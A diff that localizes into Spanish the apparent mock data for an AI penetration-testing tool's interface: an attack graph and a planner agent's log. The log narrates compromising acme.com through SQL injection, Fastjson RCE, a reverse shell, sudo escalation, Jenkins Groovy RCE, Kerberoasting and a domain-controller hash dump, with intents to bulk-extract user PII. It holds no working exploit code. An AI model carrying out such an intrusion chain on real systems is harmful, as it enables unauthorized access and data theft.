+      payload: P({ summary: "La página search: el parámetro «q» es un punto de inyección basada en errores (MSSQL)" }),
       priority: 0,
       state: "open",
       origin: "work#4",
@@ -1026,7 +1026,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "faGit",
       type: "fact",
-      payload: P({ summary: ".git Downloadable; git-dumper restores backend source code" }),
+      payload: P({ summary: ".git descargable; git-dumper restaura el código fuente del backend" }),
       priority: 0,
       state: "open",
       origin: "workG",
@@ -1035,7 +1035,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "faCreds",
       type: "fact",
-      payload: P({ summary: "Source config.php hard-coded DB password sa / Acme@2021 (Possibly common internal network)" }),
+      payload: P({ summary: "El config.php del código fuente tiene la contraseña de la base de datos embebida sa / Acme@2021 (posiblemente común en la red interna)" }),
       priority: 0,
       state: "open",
       origin: "workG",
@@ -1044,7 +1044,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa3",
       type: "fact",
-      payload: P({ summary: "shop Fingerprint matches Fastjson 1.2.24 (known deserialization RCE)" }),
+      payload: P({ summary: "shop: la huella coincide con Fastjson 1.2.24 (RCE por deserialización conocido)" }),
       priority: 0,
       state: "open",
       origin: "work#6",
@@ -1053,7 +1053,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa4",
       type: "fact",
-      payload: P({ summary: "Reverse shell successful: www-data@dmz-web01(10.0.20.15), Located in DMZ segment" }),
+      payload: P({ summary: "Shell inversa exitosa: www-data@dmz-web01(10.0.20.15), en el segmento DMZ" }),
       priority: 0,
       state: "open",
       origin: "work#7",
@@ -1062,7 +1062,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa5",
       type: "fact",
-      payload: P({ summary: "sudo -l: (ALL) NOPASSWD: /usr/bin/python3 → Can elevate privileges root" }),
+      payload: P({ summary: "sudo -l: (ALL) NOPASSWD: /usr/bin/python3 → se puede escalar a root" }),
       priority: 0,
       state: "open",
       origin: "work#8",
@@ -1071,7 +1071,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa6",
       type: "fact",
-      payload: P({ summary: "Foothold second NIC directly connected to internal 10.10.10.0/24 (crossing DMZ boundary)" }),
+      payload: P({ summary: "La segunda tarjeta de red del punto de apoyo está conectada directamente a la red interna 10.10.10.0/24 (cruzando el límite de la DMZ)" }),
       priority: 0,
       state: "open",
       origin: "work#9",
@@ -1080,7 +1080,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa7",
       type: "fact",
-      payload: P({ summary: "Internal host alive: 10.10.10.10 DC01 (domain controller)) / 10.10.10.5 FS01(SMB) / 10.10.10.20 JENKINS" }),
+      payload: P({ summary: "Hosts internos activos: 10.10.10.10 DC01 (controlador de dominio) / 10.10.10.5 FS01 (SMB) / 10.10.10.20 JENKINS" }),
       priority: 0,
       state: "open",
       origin: "work#9",
@@ -1089,7 +1089,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa8",
       type: "fact",
-      payload: P({ summary: "JENKINS Console /script unauthenticated; can execute directly Groovy" }),
+      payload: P({ summary: "La consola /script de JENKINS no pide autenticación; se puede ejecutar Groovy directamente" }),
       priority: 0,
       state: "open",
       origin: "work#11",
@@ -1098,7 +1098,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa9",
       type: "fact",
-      payload: P({ summary: "Export domain accounts from Jenkins credential store acme\\svc_deploy Plaintext password" }),
+      payload: P({ summary: "Exportar cuentas de dominio del almacén de credenciales de Jenkins: acme\\svc_deploy con contraseña en texto plano" }),
       priority: 0,
       state: "open",
       origin: "work#11",
@@ -1107,7 +1107,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa10",
       type: "fact",
-      payload: P({ summary: "Kerberoast Obtain TGS for svc_sql; crack password with hashcat Sql@2020" }),
+      payload: P({ summary: "Kerberoast: obtener el TGS de svc_sql; descifrar la contraseña con hashcat: Sql@2020" }),
       priority: 0,
       state: "open",
       origin: "work#12",
@@ -1118,7 +1118,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi1",
       type: "finding",
-      payload: P({ summary: "Backend default password admin/admin123" }),
+      payload: P({ summary: "Contraseña por defecto del backend admin/admin123" }),
       priority: 0,
       state: "confirmed",
       origin: "work#2",
@@ -1127,7 +1127,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi2",
       type: "finding",
-      payload: P({ summary: "SQL Injection (search q) can read acme_prod database" }),
+      payload: P({ summary: "Inyección SQL (search q): permite leer la base de datos acme_prod" }),
       priority: 0,
       state: "confirmed",
       origin: "work#4",
@@ -1136,7 +1136,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi3",
       type: "finding",
-      payload: P({ summary: "IDOR: /v1/orders?id= Can read others' orders via privilege escalation" }),
+      payload: P({ summary: "IDOR: /v1/orders?id= permite leer pedidos de otros escalando privilegios" }),
       priority: 0,
       state: "confirmed",
       origin: "work#5",
@@ -1145,7 +1145,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiSrc",
       type: "finding",
-      payload: P({ summary: "Source code leak plus hard-coded database credentials (sa/Acme@2021)" }),
+      payload: P({ summary: "Fuga de código fuente y credenciales de base de datos embebidas (sa/Acme@2021)" }),
       priority: 0,
       state: "confirmed",
       origin: "workG",
@@ -1154,7 +1154,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiRce",
       type: "finding",
-      payload: P({ summary: "shop Fastjson Deserialization RCE; gain server command execution" }),
+      payload: P({ summary: "shop: RCE por deserialización de Fastjson; se obtiene ejecución de comandos en el servidor" }),
       priority: 0,
       state: "confirmed",
       origin: "work#7",
@@ -1163,7 +1163,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiPriv",
       type: "finding",
-      payload: P({ summary: "DMZ Foothold local privilege escalation to root (sudo NOPASSWD misconfiguration)" }),
+      payload: P({ summary: "DMZ: escalada de privilegios local a root (configuración incorrecta de sudo NOPASSWD)" }),
       priority: 0,
       state: "confirmed",
       origin: "work#8",
@@ -1172,7 +1172,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiJenkins",
       type: "finding",
-      payload: P({ summary: "Unauthenticated internal Jenkins Groovy → Server RCE" }),
+      payload: P({ summary: "Jenkins interno sin autenticación: Groovy → RCE en el servidor" }),
       priority: 0,
       state: "confirmed",
       origin: "work#11",
@@ -1181,7 +1181,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiKerb",
       type: "finding",
-      payload: P({ summary: "Kerberoasting Crack domain service account svc_sql password" }),
+      payload: P({ summary: "Kerberoasting: descifrar la contraseña de la cuenta de servicio del dominio svc_sql" }),
       priority: 0,
       state: "confirmed",
       origin: "work#12",
@@ -1190,7 +1190,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiDC",
       type: "finding",
-      payload: P({ summary: "Compromised domain controller DC01 (Domain Admin); internal target achieved" }),
+      payload: P({ summary: "Controlador de dominio DC01 comprometido (administrador de dominio); objetivo interno alcanzado" }),
       priority: 0,
       state: "confirmed",
       origin: "work#13",
@@ -1201,7 +1201,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "h1",
       type: "hint",
-      payload: P({ summary: "Backend uses Element-UI; prioritize default password list" }),
+      payload: P({ summary: "El backend usa Element-UI; priorizar la lista de contraseñas por defecto" }),
       priority: 5,
       state: "consumed",
       origin: "mainagent",
@@ -1210,7 +1210,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "h2",
       type: "hint",
-      payload: P({ summary: "Prioritize internal Jenkins: unauthenticated /script endpoint Groovy RCE" }),
+      payload: P({ summary: "Priorizar el Jenkins interno: endpoint /script sin autenticación, RCE por Groovy" }),
       priority: 6,
       state: "consumed",
       origin: "mainagent",
@@ -1219,7 +1219,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "h3",
       type: "hint",
-      payload: P({ summary: "Use DB passwords from source code for internal spraying; likely reusable" }),
+      payload: P({ summary: "Usar las contraseñas de base de datos del código fuente para rociar en la red interna; probablemente se reutilizan" }),
       priority: 6,
       state: "consumed",
       origin: "mainagent",
@@ -1303,14 +1303,14 @@ export const activity: Activity[] = [
   // planner: cadena de decisión completa en cada ronda: leer la situación → traer lo producido por
   // los workers para contrastar → evaluar los objetivos → asignar direcciones con add_intent
   // ── Ronda 0 · Descomposición de objetivos y primeras intenciones (2026-07-24 09:12) ──
-  { seq: 1000, worker: "planner", ts: T("2026-07-24T09:12:10Z"), kind: "round", summary: "Round 0 · Target decomposition" },
+  { seq: 1000, worker: "planner", ts: T("2026-07-24T09:12:10Z"), kind: "round", summary: "Ronda 0 · Descomposición del objetivo" },
   {
     seq: 1001,
     worker: "planner",
     ts: T("2026-07-24T09:12:25Z"),
     kind: "thinking",
     summary:
-      "graph_overview: goals Target layer split: g1 obtain acme.com admin rights, g2 read user data; no facts yet; asset scope acme.com + C-segment; initial entry points www, admin, api, shop, vpn; perform lightweight read-only probing.",
+      "graph_overview: división de la capa de objetivos: g1 obtener privilegios de administrador en acme.com, g2 leer datos de usuarios; aún sin hechos; alcance de activos acme.com + segmento C; puntos de entrada iniciales www, admin, api, shop, vpn; hacer un sondeo ligero de solo lectura.",
   },
   {
     seq: 1002,
@@ -1320,7 +1320,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "p0-probe",
     summary: "curl -sI https://acme.com; curl -sI https://admin.acme.com",
-    detail: "Initial situation nearly empty; proceed ≤3 Next read-only probe to align initial intent direction (no enumeration/validation; that's for workers).",
+    detail: "Situación inicial casi vacía; avanzar con ≤3 sondeos de solo lectura para alinear la dirección inicial (sin enumeración ni validación; eso es para los workers).",
   },
   {
     seq: 1003,
@@ -1330,8 +1330,8 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "p0-probe",
     summary:
-      "acme.com → 302 → www; Server: nginx/1.24.0\nadmin.acme.com → 200, X-Powered-By Default; body matches element-ui/vue signatures",
-    detail: "admin Separate admin login page; verify five entry points and refine initial intent description.",
+      "acme.com → 302 → www; Server: nginx/1.24.0\nadmin.acme.com → 200, X-Powered-By por defecto; el cuerpo coincide con las firmas de element-ui/vue",
+    detail: "admin: página de inicio de sesión del backend aparte; verificar los cinco puntos de entrada y afinar la descripción de la intención inicial.",
   },
   {
     seq: 1004,
@@ -1340,9 +1340,9 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p0-ai",
-    summary: "add_intent × 4 (Batch assign first exploration directions)",
+    summary: "add_intent × 4 (asignar en lote las primeras direcciones de exploración)",
     detail:
-      "intents=[\n  { summary: 'Logged into admin backend, enumerated user management/export interfaces and batch retrieved user sensitive fields', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'api.acme.com order IDOR iterated order_id to batch retrieve user orders/PII', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\nNote: i3/i5 are already running; this round uses more precise data retrieval descriptions + raises priority (→9) for added emphasis, without assigning duplicate synonymous intents.",
+      "intents=[\n  { summary: 'Se entró al backend de administración, se enumeraron las interfaces de gestión/exportación de usuarios y se obtuvieron en lote campos sensibles de usuarios', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'IDOR en los pedidos de api.acme.com: se iteró order_id para obtener en lote pedidos/PII de usuarios', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\nNota: i3/i5 ya están en marcha; esta ronda usa descripciones de obtención de datos más precisas y sube la prioridad (→9) para dar énfasis, sin asignar intenciones sinónimas duplicadas.",
   },
   {
     seq: 1005,
@@ -1351,8 +1351,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p0-ai",
-    summary: "4 intents created → ids=[i1, i2, i4, i5], Connected frontier",
-    detail: "Maintain diverse routes: i1 reconnaissance, i2 (g1 auth path), i4/i5 (g2 data path); two parallel mechanisms, avoid early convergence.",
+    summary: "4 intenciones creadas → ids=[i1, i2, i4, i5], frontera conectada",
+    detail: "Mantener rutas diversas: i1 reconocimiento, i2 (ruta de autenticación de g1), i4/i5 (ruta de datos de g2); dos mecanismos en paralelo, evitar converger pronto.",
   },
   {
     seq: 1006,
@@ -1360,18 +1360,18 @@ export const activity: Activity[] = [
     ts: T("2026-07-24T09:13:05Z"),
     kind: "text",
     summary:
-      "Round derives first 4 intents: i1 asset reconnaissance, i2 backend credentials, i4 injection, i5 API privilege escalation. g1 follows i2, g2 follows i4/i5; both targets have separate entry points. Await worker facts before augmenting via lineage.",
+      "La ronda deriva las primeras 4 intenciones: i1 reconocimiento de activos, i2 credenciales del backend, i4 inyección, i5 escalada de privilegios en la API. g1 sigue a i2, g2 sigue a i4/i5; ambos objetivos tienen puntos de entrada separados. Esperar hechos de los workers antes de ampliar por linaje.",
   },
 
   // ── Ronda 1 · Ampliación de la superficie de ataque (2026-07-25 14:12) ──
-  { seq: 1100, worker: "planner", ts: T("2026-07-25T14:12:00Z"), kind: "round", summary: "Round 1 · Attack surface escalation" },
+  { seq: 1100, worker: "planner", ts: T("2026-07-25T14:12:00Z"), kind: "round", summary: "Ronda 1 · Escalada de la superficie de ataque" },
   {
     seq: 1101,
     worker: "planner",
     ts: T("2026-07-25T14:12:15Z"),
     kind: "thinking",
     summary:
-      "Reference recent_facts: workG returned faGit '.git downloadable, git-dumper recovered backend source' and faCreds 'config.php hard-coded' sa/Acme@2021 (Compared to recent_facts: workG fetched .git (git-dumper recovered source) and hard-coded config.php credentials (sa/Acme@2021); work#6 identified Fastjson 1.2.24 RCE in shop]: ① Hard-coded DB password may be reused across internal network; ② Fastjson Mature RCE technique available, opening a path distinct from auth/injection: direct RCE from shop into DMZ. Pull faGit details to verify artifacts.",
+      "Comparando con recent_facts: workG devolvió faGit '.git descargable, git-dumper recuperó el código fuente del backend' y faCreds 'config.php con credenciales embebidas' sa/Acme@2021; work#6 identificó Fastjson 1.2.24 RCE en shop: ① la contraseña de base de datos embebida puede reutilizarse en la red interna; ② hay una técnica madura de RCE con Fastjson que abre una vía distinta de la de autenticación/inyección: RCE directo desde shop hacia la DMZ. Traer los detalles de faGit para verificar los artefactos.",
   },
   {
     seq: 1102,
@@ -1380,8 +1380,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "node_detail",
     tool_use_id: "p1-nd",
-    summary: "node_detail(faGit): Validate source-code artifacts from workG",
-    detail: "add_intent First check what worker actually recovered to avoid fingerprint-based speculation.",
+    summary: "node_detail(faGit): validar los artefactos de código fuente de workG",
+    detail: "add_intent: primero revisar qué recuperó realmente el worker para no especular según la huella.",
   },
   {
     seq: 1103,
@@ -1391,8 +1391,8 @@ export const activity: Activity[] = [
     tool: "node_detail",
     tool_use_id: "p1-nd",
     summary:
-      "faGit Evidence: git-dumper recovered config.php, db.php, order_api.php; inside config.php $db=['host'=>'10.10.10.5','user'=>'sa','pass'=>'Acme@2021']",
-    detail: "Hard-coded reference to internal 10.10.10.5 (FS01) validates internal credential inference; reusable after RCE.",
+      "faGit, evidencia: git-dumper recuperó config.php, db.php, order_api.php; dentro de config.php $db=['host'=>'10.10.10.5','user'=>'sa','pass'=>'Acme@2021']",
+    detail: "La referencia embebida a la interna 10.10.10.5 (FS01) valida la inferencia de credenciales internas; reutilizable tras el RCE.",
   },
   {
     seq: 1104,
@@ -1401,9 +1401,9 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p1-ai",
-    summary: "add_intent × 2 (Fastjson Breakthrough chain; assign first executable step in serial)",
+    summary: "add_intent × 2 (cadena de ruptura de Fastjson; asignar en serie el primer paso ejecutable)",
     detail:
-      "intents=[\n  { summary: 'shop.acme.com Deep component fingerprinting + Fastjson 1.2.24 CVE linking (gadget chain confirmed); craft Fastjson payload to trigger shop RCE and get reverse shell; strong serial dependency chain (TodoWrite))', asset_ids: [shop], parent_ids: [fa3], priority: 7 },\n  { summary: 'Craft Fastjson deserialization payload to trigger shop RCE and obtain reverse shell shell', asset_ids: [shop], parent_ids: [fa3], priority: 9 },\n]\nNote: This is a strong-dependency serial chain; TODO record fingerprint→RCE→Three-step foothold privilege escalation; this round assigns first two steps (privilege escalation depends on shell output, next round will continue).",
+      "intents=[\n  { summary: 'shop.acme.com: huella profunda de componentes + enlace del CVE de Fastjson 1.2.24 (cadena de gadgets confirmada); construir una carga de Fastjson para disparar el RCE de shop y obtener una shell inversa; cadena de dependencia serial fuerte (TodoWrite)', asset_ids: [shop], parent_ids: [fa3], priority: 7 },\n  { summary: 'Construir una carga de deserialización de Fastjson para disparar el RCE de shop y obtener una shell inversa', asset_ids: [shop], parent_ids: [fa3], priority: 9 },\n]\nNota: es una cadena serial de dependencia fuerte; TODO registra huella→RCE→escalada de privilegios del punto de apoyo en tres pasos; esta ronda asigna los dos primeros pasos (la escalada depende de la salida de la shell, sigue en la próxima ronda).",
   },
   {
     seq: 1105,
@@ -1412,7 +1412,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p1-ai",
-    summary: "2 intents created → ids=[i6, i7], Lineage linked via fa3",
+    summary: "2 intenciones creadas → ids=[i6, i7], linaje enlazado por fa3",
   },
   {
     seq: 1106,
@@ -1420,7 +1420,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-25T14:13:00Z"),
     kind: "text",
     summary:
-      "Situation escalated: source code, hard-coded internal creds, and Fastjson RCE create new breakthrough; registered g3 to breach DMZ and establish foothold; deploy i6 (fingerprint/CVE mapping) and i7 (trigger RCE); DMZ privilege escalation relies on shell, queued for next round.",
+      "Situación escalada: el código fuente, las credenciales internas embebidas y el RCE de Fastjson crean una nueva ruptura; se registró g3 para romper la DMZ y establecer un punto de apoyo; se despliegan i6 (huella/mapeo de CVE) e i7 (disparar el RCE); la escalada en la DMZ depende de la shell y queda en cola para la próxima ronda.",
   },
 
   // ── Ronda 2 · Punto de apoyo establecido, paso a la red interna (2026-07-25 20:25) ──
@@ -1429,7 +1429,7 @@ export const activity: Activity[] = [
     worker: "planner",
     ts: T("2026-07-25T20:25:00Z"),
     kind: "round",
-    summary: "Round 2 · Foothold established, pivot to internal network",
+    summary: "Ronda 2 · Punto de apoyo establecido, pivote a la red interna",
   },
   {
     seq: 1201,
@@ -1437,7 +1437,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-25T20:25:18Z"),
     kind: "thinking",
     summary:
-      "Reference lineage: i7 returned fa4 'reverse shell' shell www-data@dmz-web01(10.0.20.15), Located in DMZ segment; privilege chain returned fa5 'sudo -l matches' NOPASSWD python3 → Privilege escalation to root; fa6 establishes a second NIC directly to internal 10.10.10.0/24. g3’s acceptance (bypass DMZ + foothold) is already satisfied by fa4 + fa6. Verify fa6’s internal reachability first. prove_goal.",
+      "Linaje de referencia: i7 devolvió fa4 'shell inversa' www-data@dmz-web01(10.0.20.15), en el segmento DMZ; la cadena de privilegios devolvió fa5 'sudo -l coincide' NOPASSWD python3 → escalada a root; fa6 establece una segunda tarjeta de red conectada directamente a la interna 10.10.10.0/24. La aceptación de g3 (saltar la DMZ + punto de apoyo) ya la cumplen fa4 + fa6. Verificar primero el alcance interno de fa6: prove_goal.",
   },
   {
     seq: 1202,
@@ -1446,7 +1446,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "node_detail",
     tool_use_id: "p2-nd",
-    summary: "node_detail(fa6): Confirm dual NIC connectivity to internal network",
+    summary: "node_detail(fa6): confirmar la conectividad por doble tarjeta de red hacia la red interna",
   },
   {
     seq: 1203,
@@ -1455,7 +1455,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "node_detail",
     tool_use_id: "p2-nd",
-    summary: "fa6 Evidence: ip a → eth0 10.0.20.15(DMZ) / eth1 10.10.10.15(Internal network ping to 10.10.10.10 succeeded, confirming DMZ boundary crossing.",
+    summary: "fa6, evidencia: ip a → eth0 10.0.20.15(DMZ) / eth1 10.10.10.15(interna); el ping a 10.10.10.10 funcionó, lo que confirma el cruce del límite de la DMZ.",
   },
   {
     seq: 1204,
@@ -1466,7 +1466,7 @@ export const activity: Activity[] = [
     tool_use_id: "p2-pg",
     summary: "prove_goal(g3, evidence=fa6)",
     detail:
-      "reason: i7 RCE Obtained DMZ foothold (fa4), escalated to root via fa5, and fa6 proved second NIC direct to internal network and pinged DC01: acceptance of “bypass DMZ and establish internal foothold” achieved.",
+      "motivo: el RCE de i7 obtuvo el punto de apoyo en la DMZ (fa4), se escaló a root con fa5 y fa6 probó la segunda tarjeta de red conectada directamente a la red interna y con ping a DC01: se logró la aceptación de «saltar la DMZ y establecer un punto de apoyo interno».",
   },
   {
     seq: 1205,
@@ -1475,7 +1475,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p2-pg",
-    summary: "goal g3 → met (Evidence: fa6 connected; g1/g2/g4 still pending, task continues",
+    summary: "objetivo g3 → cumplido (evidencia: fa6 conectado); g1/g2/g4 siguen pendientes, la tarea continúa",
   },
   {
     seq: 1206,
@@ -1484,9 +1484,9 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p2-ai",
-    summary: "add_intent × 4 (Use foothold as pivot for internal lateral movement)",
+    summary: "add_intent × 4 (usar el punto de apoyo como pivote para el movimiento lateral interno)",
     detail:
-      "intents=[\n  { summary: 'Use dmz-web01 as pivot to discover hosts and identify ports on internal network 10.10.10.0/24', asset_ids: [dmz-web01], parent_ids: [fa6], priority: 8 },\n  { summary: 'Internal lateral movement: reuse hard-coded credentials sa/Acme@2021 Perform credential reuse and password spraying', parent_ids: [faCreds], priority: 8 },\n  { summary: 'Use dmz-web01 as pivot for internal host/port discovery (10.10.10.0/24); lateral moves: reuse hard-coded sa/Acme@2021 for credential reuse & password spraying, unauthorized Groovy RCE on Jenkins (10.10.10.20), and Kerberoasting domain service accounts. Host discovery first, other three run in parallel.(RCE)', parent_ids: [fa6], priority: 9 },\n  { summary: 'Kerberoasting domain service accounts and offline cracking', parent_ids: [fa6], priority: 8 },\n]\nUse dmz-web01 as pivot for internal host/port discovery (10.10.10.0/24); lateral moves: reuse hard-coded sa/Acme@2021 for credential reuse & password spraying, unauthorized Groovy RCE on Jenkins (10.10.10.20), and Kerberoasting domain service accounts. Host discovery first, other three run in parallel.",
+      "intents=[\n  { summary: 'Usar dmz-web01 como pivote para descubrir hosts e identificar puertos en la red interna 10.10.10.0/24', asset_ids: [dmz-web01], parent_ids: [fa6], priority: 8 },\n  { summary: 'Movimiento lateral interno: reutilizar las credenciales embebidas sa/Acme@2021 para reutilización de credenciales y rociado de contraseñas', parent_ids: [faCreds], priority: 8 },\n  { summary: 'Usar dmz-web01 como pivote para descubrir hosts/puertos internos (10.10.10.0/24); movimiento lateral: reutilizar sa/Acme@2021 embebidas para reutilización de credenciales y rociado, RCE por Groovy sin autorización en Jenkins (10.10.10.20) y Kerberoasting de cuentas de servicio del dominio. Primero el descubrimiento de hosts; los otros tres en paralelo (RCE).', parent_ids: [fa6], priority: 9 },\n  { summary: 'Kerberoasting de cuentas de servicio del dominio y descifrado offline', parent_ids: [fa6], priority: 8 },\n]\nUsar dmz-web01 como pivote para descubrir hosts/puertos internos (10.10.10.0/24); movimiento lateral: reutilizar sa/Acme@2021 embebidas, RCE por Groovy sin autorización en Jenkins (10.10.10.20) y Kerberoasting de cuentas de servicio del dominio. Primero el descubrimiento de hosts; los otros tres en paralelo.",
   },
   {
     seq: 1207,
@@ -1495,7 +1495,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p2-ai",
-    summary: "4 intents created → ids=[i9, i10, i11, i12]",
+    summary: "4 intenciones creadas → ids=[i9, i10, i11, i12]",
   },
   {
     seq: 1208,
@@ -1503,18 +1503,18 @@ export const activity: Activity[] = [
     ts: T("2026-07-25T20:26:20Z"),
     kind: "text",
     summary:
-      "g3 Attack surface shifted from external to internal network; register g4 “internal lateral: capture DC01”, launch i9 (host discovery) plus i10/i11/i12 in parallel. Credential reuse anchored on faCreds: leaked external credentials fed to internal lateral.",
+      "g3: la superficie de ataque pasó de la red externa a la interna; se registra g4 «lateral interno: capturar DC01» y se lanza i9 (descubrimiento de hosts) junto con i10/i11/i12 en paralelo. La reutilización de credenciales se ancla en faCreds: las credenciales externas filtradas alimentan el lateral interno.",
   },
 
   // ── Ronda 3 · Revisión tras alcanzar el blanco (2026-07-26 00:25) ──
-  { seq: 1300, worker: "planner", ts: T("2026-07-26T00:25:00Z"), kind: "round", summary: "Round 3 · Target achievement recap" },
+  { seq: 1300, worker: "planner", ts: T("2026-07-26T00:25:00Z"), kind: "round", summary: "Ronda 3 · Resumen del logro del objetivo" },
   {
     seq: 1301,
     worker: "planner",
     ts: T("2026-07-26T00:25:16Z"),
     kind: "thinking",
     summary:
-      "Compare with this round's worker output: i9→fa7 “Internal network alive DC01/FS01/JENKINS”; i11→fa8 “Jenkins /script Unauthenticated Groovy execution + fa9: export plaintext acme\svc_deploy credential from Jenkins credential store. acme\\svc_deploy Plaintext password”; i12→fa10 “Kerberoast svc_sql TGS, hashcat Breakout Sql@2020”. svc_deploy Domain Admins: i13 used psexec to compromise DC01 and run secretsdump. Verify evidence chain before sign-off.",
+      "Comparar con la salida de los workers de esta ronda: i9→fa7 «red interna activa DC01/FS01/JENKINS»; i11→fa8 «Jenkins /script ejecuta Groovy sin autenticación» + fa9: exportar la credencial acme\svc_deploy en texto plano del almacén de credenciales de Jenkins; i12→fa10 «Kerberoast del TGS de svc_sql, hashcat descifra Sql@2020». svc_deploy es administrador de dominio: i13 usó psexec para comprometer DC01 y ejecutar secretsdump. Verificar la cadena de evidencia antes de cerrar.",
   },
   {
     seq: 1302,
@@ -1523,7 +1523,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "list_findings",
     tool_use_id: "p3-lf",
-    summary: "list_findings: Verify DC01 compromise evidence",
+    summary: "list_findings: verificar la evidencia del compromiso de DC01",
   },
   {
     seq: 1303,
@@ -1533,7 +1533,7 @@ export const activity: Activity[] = [
     tool: "list_findings",
     tool_use_id: "p3-lf",
     summary:
-      "F-09 “DC01 full control / secretsdump exported full-domain hash (critical evidence): psexec svc_deploy@10.10.10.10 + NTDS.dit dump); Upstream chain fa9→fa10→i13 Complete",
+      "F-09 «control total de DC01 / secretsdump exportó el hash de todo el dominio» (evidencia crítica: psexec svc_deploy@10.10.10.10 + volcado de NTDS.dit); cadena ascendente fa9→fa10→i13 completa",
   },
   {
     seq: 1304,
@@ -1544,7 +1544,7 @@ export const activity: Activity[] = [
     tool_use_id: "p3-pg",
     summary: "prove_goal(g4, evidence=F-09)",
     detail:
-      "reason: Jenkins Leak svc_deploy(Domain Admin) → psexec Control DC01 → secretsdump Full-domain hash confirmed by F-09; “internal target DC01 compromised” achieved.",
+      "motivo: Jenkins filtró svc_deploy (administrador de dominio) → psexec controla DC01 → secretsdump; el hash de todo el dominio lo confirma F-09; se logró «objetivo interno DC01 comprometido».",
   },
   {
     seq: 1305,
@@ -1553,7 +1553,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p3-pg",
-    summary: "goal g4 → met; System notice: g2 still open, not the final target, task not fully completed",
+    summary: "objetivo g4 → cumplido; aviso del sistema: g2 sigue abierto, no es el objetivo final, la tarea no está completa",
   },
   {
     seq: 1306,
@@ -1561,7 +1561,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T00:26:10Z"),
     kind: "text",
     summary:
-      "g4 Finalize: internal and external network link fully established (external) RCE → DMZ → Internal network → Compare uncovered directions: g2 “Read user sensitive data” still lacks final step, though i3 (backend UI) and i5 (API IDOR) already cover it and are running. No new uncovered direction this round: set intent to zero and wait for i3/i5 output.",
+      "g4 cerrado: el enlace entre la red externa e interna quedó completo (externa) RCE → DMZ → red interna → comparar las direcciones no cubiertas: g2 «leer datos sensibles de usuarios» aún no tiene el paso final, aunque i3 (UI del backend) e i5 (IDOR de la API) ya lo cubren y están en marcha. Esta ronda no hay nueva dirección sin cubrir: poner la intención a cero y esperar la salida de i3/i5.",
   },
 
   // ── Ronda 4 · Panel de administración alcanzado, convergencia de g2 (2026-07-26 03:55) ──
@@ -1570,7 +1570,7 @@ export const activity: Activity[] = [
     worker: "planner",
     ts: T("2026-07-26T03:55:00Z"),
     kind: "round",
-    summary: "Round 4 · Backend achieved, converging g2",
+    summary: "Ronda 4 · Backend logrado, convergiendo g2",
   },
   {
     seq: 1401,
@@ -1578,7 +1578,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T03:55:14Z"),
     kind: "thinking",
     summary:
-      "Recent facts: work#2 used Acme@2021 from faCreds to compromise admin backend (i2 done), gaining admin rights: g1 accepted. Quantitative check on g2 “Read user sensitive data” shows only interface probing (i3/i5) with no bulk data; fail. Prohibit proving goal, raise priority to fulfill data extraction. Acme@2021 Compromised admin backend (i2 done); admin rights obtained; g1 acceptance met, stamp prove_goal. Then quantitative check: g2 “Read user sensitive data” only i3/i5 reached interface, no bulk data yet; fails, forbid prove_goal, raise priority to complete data extraction.",
